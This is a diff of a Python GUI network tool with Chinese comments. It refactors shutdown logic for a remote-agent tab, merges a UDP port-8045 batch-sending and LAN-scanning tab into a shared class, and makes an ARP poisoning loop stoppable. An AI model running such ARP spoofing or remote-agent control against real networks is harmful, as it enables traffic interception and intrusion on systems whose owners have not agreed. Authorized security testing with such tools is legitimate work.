-            except Exception:
-                pass
+        agent, session = self.agent, self.session
         self.agent = None
-        if self.session is not None:
-            self.session.stop(close_agent=False)
-            self.session = None
+        self.session = None
         self.btn_bye.config(state="disabled")
         self.btn_deploy.config(state="normal")
         self._agent_state("● 未连接", "#666666")
         self._alog("已断开 Agent 连接", "info")
+
+        def work():
+            if agent is not None:
+                try:
+                    agent.bye()
+                except Exception as exc:
+                    self._alog("发送退出指令失败: %s" % exc, "warn")
+                try:
+                    agent.close()
+                except Exception as exc:
+                    self._alog("关闭 Agent 连接失败: %s" % exc, "err")
+            if session is not None:
+                session.stop(close_agent=False)
+            return True
+
+        def done(_r):
+            self._closing = False
+
+        def failed(exc):
+            self._closing = False
+            self._alog("断开时回收服务失败: %s" % exc, "err")
+
+        self.app.bg.submit(work, on_done=done, on_error=failed)
 
     # ---- 通用执行封装 --------------------------------------------------
     def _need(self):
@@ -896,6 +1133,7 @@ class Mmpc9030Tab(ttk.Frame):
 
     def _fill_files(self, payload):
         path, entries = payload
+        path = _norm_remote(path)
         self._cur_path = path
         self.v_remote_path.set(path)
         self._entries = {}
@@ -913,7 +1151,8 @@ class Mmpc9030Tab(ttk.Frame):
     def _up_dir(self):
         if not self._need():
             return
-        self.v_remote_path.set(S.remote_parent(self.v_remote_path.get().strip()))
+        # 统一规范化：避免默认值/手工输入里的双反斜杠让 remote_parent 算出畸形路径
+        self.v_remote_path.set(_norm_remote(S.remote_parent(self.v_remote_path.get().strip())))
         self._refresh()
 
     def _selected_entry(self, quiet=True):
@@ -1088,237 +1327,45 @@ class Mmpc9030Tab(ttk.Frame):
         self._alog(text, "done")
 
 
-class Liss8045Tab(ttk.Frame):
+    def shutdown(self):
+        """退出钩子（R36）：停掉 Agent 连接、会话服务（三个 listener）、心跳线程与预设。"""
+        self._closing = True
+        self._watch_stop.set()
+        self._deploying = False
+        agent, session = self.agent, self.session
+        self.agent = None
+        self.session = None
+
+        if agent is not None:
+            def close_agent():
+                try:
+                    agent.bye()
+                finally:
+                    agent.close()
+            _stop_with_timeout("Agent 连接", close_agent, self.log)
+        if session is not None:
+            _stop_with_timeout("Agent 会话",
+                               lambda: session.stop(close_agent=False), self.log)
+        self.pane.shutdown()
+
+
+class Liss8045Tab(UdpBatchTab):
+    """8045 LissHelper 页：共用三栏 + 「一键探测回包」（R54 与 9030 合并）。"""
+
     def __init__(self, parent, app):
-        ttk.Frame.__init__(self, parent, padding=4)
-        self.app = app
-        left = ttk.Frame(self)
-        left.grid(row=0, column=0, sticky="nsw", padx=(0, 6))
+        UdpBatchTab.__init__(self, parent, app, port=8045,
+                             catalog=L, payload_api=LS, kind_label="8045")
+        # 8045 链路响应比 9030 更短，超时沿用旧界面的 1.2s
+        self.timeout = 1.2
 
-        # 与 9030 页一致：目标与批量合并成一个输入框（单发取第一个，批量发全部）
-        self.v_host = tk.StringVar(value="127.0.0.1")
-        self.v_batch = self.v_host
-        ttk.Label(left, text="目标/批量").grid(row=0, column=0, sticky="w", padx=(0, 6), pady=2)
-        self.e_target = ttk.Entry(left, textvariable=self.v_host, width=22)
-        self.e_target.grid(row=0, column=1, sticky="we", pady=2)
-        ttk.Button(left, text="扫描局域网…", command=self.scan_lan).grid(
-            row=0, column=2, sticky="w", padx=(4, 0))
-
-        self.v_workers = tk.StringVar(value="16")
-        ttk.Label(left, text="批量并发").grid(row=1, column=0, sticky="w", padx=(0, 6), pady=2)
-        self.e_workers = ttk.Entry(left, textvariable=self.v_workers, width=6)
-        self.e_workers.grid(row=1, column=1, sticky="w", pady=2)
-
-        self.lbl_batch = ttk.Label(left, text="", foreground="#666666")
-        self.lbl_batch.grid(row=2, column=0, columnspan=3, sticky="w")
-        self.table = CommandTable(left, [(c["type"], c["desc"], c["risk"]) for c in L.COMMANDS],
-                                  on_select=self._select)
-        self.table.grid(row=3, column=0, columnspan=3, sticky="nsew", pady=4)
-        left.rowconfigure(3, weight=1)
-        left.columnconfigure(1, weight=1)
-        self.v_host.trace_add("write", lambda *_a: self._update_batch_hint())
-
-        mid = ttk.Frame(self)
-        mid.grid(row=0, column=1, sticky="nsew", padx=(0, 6))
-        mid.columnconfigure(0, weight=1)
-
-        # 1) 参数：当前命令的字段
-        self.form_holder = ttk.LabelFrame(mid, text="参数", padding=6)
-        self.form_holder.grid(row=0, column=0, sticky="we")
-        self.form = None
-
-        # 2) 报文正文：参数详情放下面
-        body_box = ttk.LabelFrame(mid, text="报文正文", padding=4)
-        body_box.grid(row=1, column=0, sticky="nsew", pady=(6, 0))
-        body_box.rowconfigure(0, weight=1)
-        body_box.columnconfigure(0, weight=1)
-        mid.rowconfigure(1, weight=1)
-        self.preview = tk.Text(body_box, height=10, wrap="word", font=("Consolas", 9))
-        self.preview.grid(row=0, column=0, sticky="nsew")
-        self.lbl_size = ttk.Label(mid, text="", foreground="#666666")
-        self.lbl_size.grid(row=2, column=0, sticky="w", pady=(2, 0))
-
-        right = ttk.Frame(self)
-        right.grid(row=0, column=2, sticky="nsew")
-        right.columnconfigure(0, weight=1)
-        right.rowconfigure(1, weight=1)
-
-        # 发送报文：动作紧贴日志上方
-        send_box = ttk.LabelFrame(right, text="发送报文", padding=4)
-        send_box.grid(row=0, column=0, sticky="we")
-        line1 = ttk.Frame(send_box)
-        line1.pack(fill="x")
-        ttk.Button(line1, text="发送", command=self.send).pack(side="left")
-        ttk.Button(line1, text="发送到批量", command=self.send_batch).pack(side="left", padx=4)
-        self.v_want = tk.BooleanVar(value=True)
-        ttk.Checkbutton(line1, text="等待回包", variable=self.v_want).pack(side="left", padx=6)
-        line2 = ttk.Frame(send_box)
+    def _build_preset_area(self, parent):
+        """发送区下方：本机探针一键回包（8045 独有）。"""
+        line2 = ttk.Frame(parent)
         line2.pack(fill="x", pady=(3, 0))
-        ttk.Button(line2, text="一键探测回包", command=self.probe).pack(side="left")
+        self.btn_probe = ttk.Button(line2, text="一键探测回包", command=self.probe)
+        self.btn_probe.pack(side="left")
         ttk.Label(line2, text="本机探针 → probe8045_output/", foreground="#666666",
                   wraplength=240, justify="left").pack(side="left", padx=(6, 0))
-
-        log_box = ttk.LabelFrame(right, text="日志", padding=4)
-        log_box.grid(row=1, column=0, sticky="nsew", pady=(6, 0))
-        log_box.rowconfigure(0, weight=1)
-        log_box.columnconfigure(0, weight=1)
-        self.log = LogPanel(log_box, height=18)
-        self.log.grid(row=0, column=0, sticky="nsew")
-        ttk.Button(log_box, text="清空", command=self.log.clear).grid(
-            row=1, column=0, sticky="e", pady=(2, 0))
-
-        self.rowconfigure(0, weight=1)
-        self.columnconfigure(1, weight=1)
-        self.columnconfigure(2, weight=1)
-        self._select(L.COMMANDS[0]["type"])
-        self._update_batch_hint()
-
-    def _targets(self):
-        """解析「目标/批量」输入框里的全部目标。"""
-        return NET.parse_targets(self.v_host.get().strip())
-
-    def _batch_targets(self):
-        return self._targets()
-
-    def _batch_workers(self):
-        try:
-            return max(1, min(128, int(self.v_workers.get())))
-        except (AttributeError, ValueError):
-            return 16
-
-    def _update_batch_hint(self):
-        try:
-            targets = self._batch_targets()
-            if len(targets) <= 1:
-                text = "将发送到 1 个目标（单发）"
-            else:
-                text = "共 %d 个目标：单发只发第一个，批量全发，并发 %d" % (
-                    len(targets), self._batch_workers())
-            if any(":" in t for t in targets):
-                text += "（只填主机/IP，端口固定 8045）"
-            self.lbl_batch.config(text=text)
-        except Exception as exc:
-            self.lbl_batch.config(text="目标解析失败: %s" % exc)
-
-    def _first_target(self, who):
-        """单发/探针取第一个目标；多个目标时提示改用批量。"""
-        try:
-            targets = self._targets()
-        except Exception as exc:
-            self.log.log("目标解析失败: %s" % exc, "err")
-            return None
-        if not targets:
-            self.log.log("请先填写目标 IP", "err")
-            return None
-        if len(targets) > 1:
-            self.log.log("已填 %d 个目标，%s只针对第一个 %s（全部发送请用「发送到批量」）" % (
-                len(targets), who, targets[0]), "warn")
-        return targets[0]
-
-    def scan_lan(self):
-        def use(hosts):
-            if not hosts:
-                return
-            self.v_host.set(", ".join(hosts))
-            self.log.log("扫描选中 %d 台，已填入「目标/批量」" % len(hosts), "done")
-        ScanDialog(self.winfo_toplevel(), use, title="扫描局域网 → 8045 批量",
-                   defaults={"mode": "udp8045"})
-
-    def send_batch(self):
-        try:
-            obj = LS.build_payload(self.current, self.form.get())
-        except Exception as exc:
-            self.log.log(str(exc), "err")
-            return
-        targets = self._batch_targets()
-        if not targets:
-            self.log.log("没有目标", "err")
-            return
-        want = bool(self.v_want.get()) and bool(self.current.get("replies"))
-
-        workers = self._batch_workers()
-        self._batch_t0 = time.time()
-        self.log.log("批量发送：%d 个目标，并发 %d" % (len(targets), workers), "info")
-
-        def work():
-            return LS.send_many(targets, 8045, obj, timeout=1.2,
-                                want_reply=want, workers=workers, drain=False)
-        self.app.bg.submit(
-            work,
-            on_done=lambda rows: self._after_batch(rows, want),
-            on_error=lambda exc: self.log.log("批量发送失败: %s" % exc, "err"))
-
-    def _after_batch(self, rows, want):
-        ok = fail = replies = 0
-        for host, res in rows:
-            if res["error"]:
-                fail += 1
-                self.log.log("→ %s 失败: %s" % (host, res["error"]), "err")
-                continue
-            ok += 1
-            self.log.log("→ %s %s (%d B)" % (host, self.current["type"], res["bytes"]), "done")
-            for rep in res["replies"]:
-                replies += 1
-                self.log.log("   ← %s %r" % (rep["from"], rep["text"]), "info")
-            if want and not res["replies"]:
-                self.log.log("   ← %s 无回包（超时）" % host, "warn")
-        cost = ""
-        if getattr(self, "_batch_t0", None):
-            cost = "，耗时 %.1f s" % (time.time() - self._batch_t0)
-            self._batch_t0 = None
-        self.log.log("批量完成: %d 个目标，成功 %d，失败 %d，回包 %d%s" % (
-            len(rows), ok, fail, replies, cost), "done" if not fail else "warn")
-
-    def _select(self, name):
-        cmd = L.get(name) or L.COMMANDS[0]
-        for w in self.form_holder.winfo_children():
-            w.destroy()
-        self.form = FormBuilder(self.form_holder, cmd["fields"])
-        self.form.pack(fill="x")
-        self.current = cmd
-        for var in self.form.vars.values():
-            var.trace_add("write", lambda *_a: self._preview())
-        self._preview()
-
-    def _preview(self):
-        try:
-            obj = LS.build_payload(self.current, self.form.get())
-            self.preview.delete("1.0", "end")
-            self.preview.insert("1.0", json.dumps(obj, ensure_ascii=False, indent=2))
-            ok, size, msg = LS.check_payload(obj)
-            self.lbl_size.config(text="%d / %d 字节 %s" % (size, LS.MAX_PAYLOAD, "" if ok else msg),
-                                 foreground="#1e7b34" if ok else "#b00020")
-        except Exception as exc:
-            self.lbl_size.config(text=str(exc), foreground="#b00020")
-
-    def send(self):
-        try:
-            obj = LS.build_payload(self.current, self.form.get())
-        except Exception as exc:
-            self.log.log(str(exc), "err")
-            return
-        host = self._first_target("单发")
-        if host is None:
-            return
-        want = bool(self.v_want.get()) and bool(self.current.get("replies"))
-        label = self.current["type"]
-
-        def work():
-            return LS.send_one(host, 8045, obj, timeout=1.2, want_reply=want,
-                               drain=False)
-
-        def done(res):
-            if res["error"]:
-                self.log.log("发送失败: %s" % res["error"], "err")
-                return
-            self.log.log("→ %s (%d B)" % (label, res["bytes"]), "info")
-            for rep in res["replies"]:
-                self.log.log("   ← %s %r" % (rep["from"], rep["text"]), "done")
-            if not res["replies"] and want:
-                self.log.log("   ← 无回包", "warn")
-
-        self.app.bg.submit(work, on_done=done,
-                           on_error=lambda exc: self.log.log("发送失败: %s" % exc, "err"))
 
     def probe(self):
         host = self._first_target("探针")
@@ -1328,15 +1375,34 @@ class Liss8045Tab(ttk.Frame):
         def work():
             return LS.probe(out_dir=os.path.abspath("probe8045_output"),
                             host=host, on_log=None)
-        self.app.bg.submit(work, on_done=lambda s: self.log.log(
-            "探针完成: %s（详见 probe8045_output/summary.md）" % (s or {}).get("status"), "done"),
-            on_error=lambda e: self.log.log("探针失败: %s" % e, "err"))
+        self.app.bg.submit(work, on_done=self._probe_done,
+                           on_error=lambda e: self.log.log("探针失败: %s" % e, "err"))
+
+    def _probe_done(self, result):
+        """C3：probe() 改为返回 dict；过渡期兼容旧的 int 退出码（0=成功）。"""
+        if isinstance(result, dict):
+            status = result.get("status") or "未知"
+            violations = result.get("violations")
+            out_dir = result.get("out_dir") or "probe8045_output"
+            extra = "" if violations is None else "，违规 %d 项" % violations
+            self.log.log("探针完成: %s%s（详见 %s/summary.md）" % (status, extra, out_dir),
+                         "done")
+            return
+        if isinstance(result, int):
+            ok = result == 0
+            self.log.log("探针完成: %s（退出码 %d）" % ("成功" if ok else "有违规", result),
+                         "done" if ok else "warn")
+            return
+        self.log.log("探针完成: %r" % (result,), "done")
 
 
 class ArpTab(ttk.Frame):
     def __init__(self, parent, app):
         ttk.Frame.__init__(self, parent, padding=6)
         self.app = app
+        # R36：投毒循环的停止标志（服务层 poison() 没有停止参数，这里分片调用）
+        self._arp_stop = threading.Event()
+        self._poisoning = False
         left = ttk.LabelFrame(self, text="二层投毒（需 root）", padding=6)
         left.grid(row=0, column=0, sticky="nsw", padx=(0, 6))
         self.v_iface = tk.StringVar(value="eth0")
@@ -1397,13 +1463,43 @@ class ArpTab(ttk.Frame):
             interval = float(self.v_int.get() or 2)
             count = int(self.v_count.get() or 0)
         except ValueError:
+            self.log.log("间隔/次数必须是数字，已按 2s 且持续发送处理", "warn")
             interval, count = 2.0, 0
+        if interval <= 0:
+            interval = 2.0
+        self._arp_stop.clear()
+        self._poisoning = True
 
         def work():
-            return ARP.poison(iface, vip, vmac, tip, interval=interval, count=count,
-                              on_log=lambda t: self._log_async(t))
-        self.app.bg.submit(work, on_done=lambda n: self.log.log("投毒结束，发送 %s 帧" % n, "done"),
+            # 服务层 poison() 只能靠 count 结束，这里按 count=1 分片发：
+            # 每片之间用可被 shutdown() 打断的 wait，退出时不会把进程卡住（R36）
+            sent = 0
+            first = True
+            while not self._arp_stop.is_set():
+                ARP.poison(iface, vip, vmac, tip, interval=interval, count=1,
+                           on_log=(lambda t: self._log_async(t)) if first else None)
+                first = False
+                sent += 1
+                if count and sent >= count:
+                    break
+                if self._arp_stop.wait(interval):
+                    break
+            return sent
+
+        self.app.bg.submit(work, on_done=self._poison_done,
                            on_error=lambda e: self.log.log("投毒失败: %s" % e, "err"))
+
+    def _poison_done(self, sent):
+        self._poisoning = False
+        if self._arp_stop.is_set():
+            self.log.log("投毒已停止，共发送 %s 帧" % sent, "warn")
+        else:
+            self.log.log("投毒结束，发送 %s 帧" % sent, "done")
+
+    def shutdown(self):
+        """退出钩子（R36）：通知投毒循环停下（netns 实验无停止入口，只能等它跑完）。"""
+        self._arp_stop.set()
+        self._poisoning = False
 
     def restore(self):
         iface, vip, vmac = self.v_iface.get(), self.v_vip.get(), self.v_vmac.get()
